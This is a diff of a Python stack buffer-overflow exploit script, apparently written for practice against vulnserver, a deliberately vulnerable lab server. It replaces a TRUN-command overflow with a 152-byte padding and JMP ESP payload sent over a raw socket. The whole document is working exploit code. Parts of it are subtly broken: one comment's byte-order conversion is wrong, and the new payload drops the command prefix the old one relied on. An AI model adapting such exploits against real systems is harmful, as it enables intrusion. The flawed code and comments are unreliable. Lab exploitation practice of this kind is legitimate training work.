@@ -1,14 +1,16 @@
 #!/usr/bin/python3
-import sys, socket
+import socket
 
-shellcode = b"C" * 2003 + b"\xaf\x11\x50\x62"
- 
-try:
-    soc = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    soc.connect(('10.10.1.129', 9999))
-    pyload = b'TRUN /.:/' + shellcode
-    soc.send(pyload)
-    soc.close()
-except:
-    print("Error: Unable to establish connection with Server")
-    sys.exit()
+TARGET_IP   = '10.10.4.64'  # Your vulnserver IP
+TARGET_PORT = 9999          # Your vulnserver Port
+
+# UPDATE THIS after finding JMP ESP address
+JMP_ESP = b"\x90\xFB\x14\x10"   # Example: 0x1002A013 → \x13\xA0\x02\x10
+                                # Example: 0x0114FB90 → \x90\xFB\x14\x10
+payload = b"A" * 152 + JMP_ESP  # 152 padding + JMP ESP
+
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((TARGET_IP, TARGET_PORT))
+s.send(payload)
+s.close()
+print("JMP ESP sent - ESP points to buffer!")
